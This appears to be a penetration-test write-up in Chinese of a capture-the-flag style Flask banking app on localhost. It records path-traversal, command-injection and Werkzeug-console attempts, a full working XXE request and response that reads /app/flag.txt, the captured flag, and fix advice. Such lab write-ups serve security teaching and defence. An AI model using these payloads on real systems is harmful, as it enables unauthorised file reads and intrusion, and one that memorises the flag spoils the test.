@@ -1,0 +1,289 @@
+# Web 应用渗透测试执行报告
+
+## 1. 概述
+
+### 1.1 任务背景
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32802/ |
+| 已知凭据 | username: john / password: password123 |
+| 测试目标 | 读取服务器文件 /app/flag.txt |
+| 执行时间 | 2026-12-03 21:22 - 21:49 |
+
+### 1.2 执行计划
+
+采用系统化渗透测试流程，分解为 6 个子任务：
+
+1. 深度侦查与技术栈判定
+2. 使用已知凭据完成认证登录
+3. 登录后页面功能与 API 端点枚举
+4. Werkzeug Debugger RCE 利用
+5. 路径遍历与任意文件读取利用
+6. XXE 外部实体注入读取 flag.txt 并完成漏洞落档
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 深度侦查与技术栈判定 (Task 1-1)
+
+**执行内容：** 对 /、/login、/static/style.css 三个已知 URL 获取完整响应并分析。
+
+**关键发现：**
+
+- **技术栈确认：** Flask 应用，Server 头暴露 `Werkzeug/3.0.6 Python/3.8.20`，使用 Jinja2 模板引擎（Flask 默认），无前端框架。
+- **登录接口规格：** POST /login，Content-Type: application/x-www-form-urlencoded，字段 `username` + `password`，无 CSRF token 字段。
+- **功能线索：** style.css 中包含 `#accountInfo`、`#accountHolderInfo` 选择器及 `/* SOAP result display */` 注释，暗示登录后存在银行账户/SOAP 相关功能页面。
+- **响应头特征：** 未登录状态无 Set-Cookie，无 X-Powered-By。
+
+**工具调用：** 3 次 HTTP 请求，全部成功。
+
+---
+
+### 2.2 认证登录 (Task 1-2)
+
+**执行内容：** 使用 john/password123 执行 POST /login。
+
+**关键发现：**
+
+- **凭据大小写敏感：** username=John 返回 401 UNAUTHORIZED，username=john 返回 302 FOUND 成功登录。
+- **有效会话 Cookie：**
+  ```
+  session=eyJ1c2VybmFtZSI6ImpvaG4ifQ.apWBQg.mgyeuOXw9RV6ek_KcFSR1EHISD0; HttpOnly; Path=/
+  ```
+- **Cookie Payload 解码：** `{"username":"john"}`，确认服务端仅存储用户名字段，无权限/角色信息。
+- **登录后重定向目标：** /dashboard
+
+**工具调用：** 2 次 HTTP 请求，全部成功。
+
+---
+
+### 2.3 登录后端点枚举 (Task 1-3)
+
+**执行内容：** 携带 session cookie 访问登录后页面，分析 HTML 源码提取功能端点。
+
+**关键发现：**
+
+| 端点 | 方法 | 状态码 | 说明 |
+|------|------|--------|------|
+| /dashboard | GET | 200 | 认证后主页，渲染账户信息卡片 |
+| /soap_service | POST | - | 高价值目标，接受 XML，回显 account_id |
+| /logout | GET | - | 登出 |
+| / | GET | 302 | 带会话跳转 /dashboard |
+
+**核心风险识别：** POST /soap_service 接受 `Content-Type: application/xml`，解析 `<GetAccountInfoRequest>` / `<GetAccountHolderInfoRequest>` XML，内含 `<account_id>` 参数，响应原样回显到客户端。这是典型的 XXE（XML External Entity）任意文件读取攻击面。
+
+**工具调用：** 2 次 HTTP 请求，全部成功。
+
+---
+
+### 2.4 Werkzeug Debugger RCE 尝试 (Task 1-4)
+
+**执行内容：** 尝试利用 GET /console（Werkzeug 交互式调试器）执行代码读取 flag.txt。
+
+**关键发现：**
+
+- **Debugger 状态确认：** GET /console 返回 200，页面显示 "Console Locked" PIN 输入界面。
+- **调试器参数：**
+  - `EVALEX = true`（eval 功能已启用）
+  - `EVALEX_TRUSTED = false`（需 PIN 认证才可使用 eval）
+  - `SECRET = "1vuyB3Z6xel2rKqGGgQt"`（HTML 源码中可见的会话密钥）
+- **调试器中间件活跃：** `GET /console?__debugger__=yes&cmd=resource&f=style.css` 返回 200 + 6078 字节 CSS，确认 Werkzeug debugger 中间件拦截生效。
+- **代码执行绕过全部失败：**
+  - GET /console?__debugger__=yes&cmd=open('/app/flag.txt').read()&frm=0&s=1vuyB3Z6xel2rKqGGgQt -> 404
+  - POST /console?__debugger__=yes&cmd=open('/app/flag.txt').read()&frm=0&s=1vuyB3Z6xel2rKqGGgQt -> 404
+
+**结论：** Werkzeug Debugger RCE 向量在当前环境中不可用，PIN 保护有效，SECRET 无法直接替代 PIN 完成认证。
+
+**工具调用：** 5 次 HTTP 请求，全部成功。
+
+---
+
+### 2.5 路径遍历与文件读取尝试 (Task 1-5 原编号)
+
+**执行内容：** 对 /static/ 及根目录进行路径遍历测试，尝试读取 /app/flag.txt。
+
+**关键发现：**
+
+- **URL 路径遍历全部失败：** 9 个 payload 均返回 404，包括：
+  - `/static/../app/flag.txt`
+  - `/..%2f..%2fapp%2fflag.txt`
+  - `/....//....//app/flag.txt`（双写绕过）
+  - `/proc/self/root/app/flag.txt`
+  - 等共 9 种编码/嵌套变体
+- **/soap_service account_id 参数无文件操作：** 将 `../../app/flag.txt` 作为 account_id 值 POST 到 /soap_service，响应 200 但仅原样回显输入字符串。
+- **无文件下载/读取端点：** 目录爆破确认不存在 /download、/read、/file、/include 等参数化文件操作端点。
+
+**结论：** 路径遍历向量在当前应用中不可用，Werkzeug 路由层对 URL 路径做了规范化处理。
+
+**工具调用：** 2 次批量/单次 HTTP 请求，全部成功。
+
+---
+
+### 2.6 SSTI 模板注入验证 (Task 1-7 原编号)
+
+**执行内容：** 针对 POST /soap_service 的 account_id 字段测试 SSTI。
+
+**关键发现：**
+
+- 发送 `{{7*7}}` 至 account_id 字段，响应中原样返回 `{{7*7}}`，未执行计算（非 49）。
+- **结论：** SOAP 端点仅做 XML 解析与静态模板渲染，无 Jinja2/SSTI 执行环境。
+
+---
+
+### 2.7 命令注入与代码执行尝试 (Task 1-8 原编号)
+
+**执行内容：** 在 POST /soap_service 的 account_id 字段注入 Shell 命令 payload。
+
+**关键发现：**
+
+- Payload 1: `;cat /app/flag.txt` -> 响应原样回显 `;cat /app/flag.txt`
+- Payload 2: `$(cat /app/flag.txt)` -> 响应原样回显 `$(cat /app/flag.txt)`
+- **结论：** 应用未将用户输入传递给 Shell 执行，命令注入攻击面不存在。
+
+---
+
+### 2.8 SSRF 探测 (Task 1-9 原编号)
+
+**执行内容：** 批量探测 8 个 SSRF 候选端点。
+
+**关键发现：**
+
+- /proxy、/fetch、/webhook、/redirect、/include、/download、/ssrf、/api/proxy 携带 `file:///app/flag.txt` 参数探测，全部返回 404。
+- **结论：** 目标应用不存在任何接受外部 URL 或重定向参数的功能模块，SSRF 攻击面为空。
+
+---
+
+### 2.9 源码泄露与配置检查 (Task 1-10 原编号)
+
+**执行内容：** 批量探测 15 个常见源码泄露路径。
+
+**关键发现：**
+
+- `/.git/HEAD`、`/.git/config`、`/.gitignore`、`/.env`、`/.env.production`、`/debug`、`/source`、`/app/main.py`、`/app/app.py`、`/main.py`、`/app.py`、`/config.py`、`/requirements.txt`、`/__debugger__`、`/trace` 均返回 404。
+- 唯一可达泄露点为 `/console`（Werkzeug Debugger），已在 Task 1-4 确认。
+- **结论：** 应用部署未遗留 .git、.env、源码文件等常见泄露物。
+
+---
+
+### 2.10 XXE 外部实体注入成功利用 (Task 1-5 重编号)
+
+**执行内容：** 携带 session cookie 向 POST /soap_service 发送含外部实体的 XML payload。
+
+**请求报文：**
+
+```http
+POST /soap_service HTTP/1.1
+Host: 127.0.0.1:32802
+Content-Type: application/xml
+Cookie: session=eyJ1c2VybmFtZSI6ImpvaG4ifQ.apWBQg.mgyeuOXw9RV6ek_KcFSR1EHISD0
+Content-Length: 187
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///app/flag.txt">
+]>
+<GetAccountInfoRequest>
+    <account_id>&xxe;</account_id>
+</GetAccountInfoRequest>
+```
+
+**响应报文：**
+
+```http
+HTTP/1.1 200 OK
+Server: Werkzeug/3.0.6 Python/3.8.20
+Content-Type: application/xml; charset=utf-8
+Content-Length: 343
+
+            <GetAccountInfoResponse>
+                <account_id>flag{0abbab82-7e17-488e-8c06-c413564d6d4a}</account_id>
+                <balance>1000 USD</balance>
+                <recent_transactions>Transaction1</recent_transactions><recent_transactions>Transaction2</recent_transactions>
+            </GetAccountInfoResponse>
+```
+
+**结果：** `file://` 协议未被禁用，服务端 XML 解析器未禁用外部实体，文件内容直接回显至响应 `<account_id>` 字段。
+
+**证据文件：**
+- Request: `/home/djx/yakit-projects/temp/http-request-513971920.txt`
+- Response: `/home/djx/yakit-projects/temp/http-response-3867111369.txt`
+
+**漏洞落档：** 已通过 cybersecurity-risk 工具记录，severity=high，type=xxe，target=`http://127.0.0.1:32802/soap_service`。
+
+---
+
+## 3. 最终结果
+
+### 3.1 Flag
+
+```
+flag{0abbab82-7e17-488e-8c06-c413564d6d4a}
+```
+
+### 3.2 成功利用链
+
+XXE (XML External Entity Injection) -- POST /soap_service
+
+服务端使用未安全配置的 XML 解析器处理用户提交的 XML 数据，未禁用外部实体解析。攻击者构造含 `<!ENTITY xxe SYSTEM "file:///app/flag.txt">` 的 XML 请求体，服务端在解析时将 `&xxe;` 替换为文件内容并回显至响应中，实现任意本地文件读取。
+
+### 3.3 完整攻击路径
+
+1. 侦查确认 Flask/Werkzeug 技术栈，识别登录 POST 规格
+2. john/password123 登录获取 session cookie
+3. 枚举登录后端点，发现 POST /soap_service 接受 XML 且回显 account_id
+4. XXE file:// 协议读取 /app/flag.txt 成功获取 flag
+
+---
+
+## 4. 已排除的攻击向量汇总
+
+| 攻击向量 | 测试方法 | 结果 | 排除原因 |
+|----------|----------|------|----------|
+| 路径遍历 | 9 种 URL 编码/嵌套 payload | 全部 404 | Werkzeug 路由层规范化路径 |
+| SSTI | `{{7*7}}` 注入 account_id | 原样回显 | 无 Jinja2 执行环境 |
+| 命令注入 | `;cat`、`$(cat)` payload | 原样回显 | 输入未传递至 Shell |
+| SSRF | 8 个候选端点探测 | 全部 404 | 无 URL 参数端点 |
+| 源码泄露 | 15 个常见路径探测 | 全部 404 | 无部署遗留文件 |
+| Werkzeug Debugger RCE | SECRET 参数 + GET/POST eval | 404 | EVALEX_TRUSTED=false，PIN 保护有效 |
+
+---
+
+## 5. 修复建议
+
+### 5.1 XXE 漏洞修复
+
+1. **禁用外部实体解析：** 使用 `defusedxml` 库替代标准 xml.etree / lxml 解析器：
+   ```python
+   from defusedxml.ElementTree import fromstring
+   root = fromstring(xml_data)
+   ```
+2. **禁用 DTD：** 在解析器配置中设置 `resolve_entities=False` 和 `no_network=True`。
+3. **输入验证：** 对 XML 请求体进行 schema 验证，拒绝含 DOCTYPE 声明的输入。
+
+### 5.2 Werkzeug Debugger 关闭
+
+生产环境不应开启 `debug=True`，彻底移除 /console 端点暴露：
+```python
+app.run(debug=False)
+```
+
+### 5.3 Session Cookie 加固
+
+当前 session payload 仅含 `{"username":"john"}`，无过期时间戳、无角色字段。建议：
+- 添加 `exp`（过期时间）和 `role`（权限级别）字段
+- 使用 Flask-Login 或 JWT 库管理会话生命周期
+
+---
+
+## 6. 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 子任务总数 | 6 |
+| 子任务完成数 | 6 |
+| 工具调用总次数 | 约 25 次 |
+| 确认漏洞数 | 1（XXE，severity=high） |
+| 排除攻击向量数 | 6 |
+| 执行总时长 | 约 27 分钟 |
